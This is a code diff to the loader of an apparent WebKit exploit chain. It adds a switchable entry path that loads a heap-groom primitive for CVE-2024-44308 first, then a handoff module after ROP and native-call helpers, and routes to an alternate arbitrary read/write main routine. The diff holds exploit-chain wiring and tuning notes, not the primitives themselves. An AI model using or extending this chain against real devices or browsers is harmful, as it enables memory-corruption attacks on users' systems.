@@ -73,6 +73,13 @@ async function main() {
   // Cache-bust every asset: the Guide caches repeated asset URLs across
   // page loads AND reboots, so a static URL silently serves a stale file
   // after edits (proven 2026-12-09: patched boot.js never took effect).
+  if (typeof window !== 'undefined' && window.USE_CVE_ENTRY) {
+    // The CVE-2024-44308 groom is heap-adjacency + global-layout sensitive; run it
+    // in the FRESHEST context (before the chain populates heap/JIT/globals), closest
+    // to the jsc-isolation layout it was tuned in. cve_primitive is self-contained
+    // (only beacon is referenced, guarded), so it is safe to load before core.js.
+    await load_script('src/webkit/cve_primitive.js?v=' + Date.now());
+  }
   await load_script('src/core.js?v=' + Date.now());
   logger.init();
 
@@ -103,9 +110,14 @@ async function main() {
   await load_script('src/native/rop.js?v=' + Date.now());
   await load_script('src/native/call.js?v=' + Date.now());
   await load_script('src/native/arena.js?v=' + Date.now());
+  if (typeof window !== 'undefined' && window.USE_CVE_ENTRY) {
+    // Primitive was loaded first (fresh context); now the handoff builder, which
+    // reuses arw.js/boot.js globals.
+    await load_script('src/webkit/cve_entry.js?v=' + Date.now());
+  }
   await load_script('src/userland.js?v=' + Date.now());
 
-  const result = await arw_main();
+  const result = await (typeof window !== 'undefined' && window.USE_CVE_ENTRY ? cve_arw_main() : arw_main());
 
   if (!result.ok) {
     logger.error(`verdict: ${result.verdict}`);
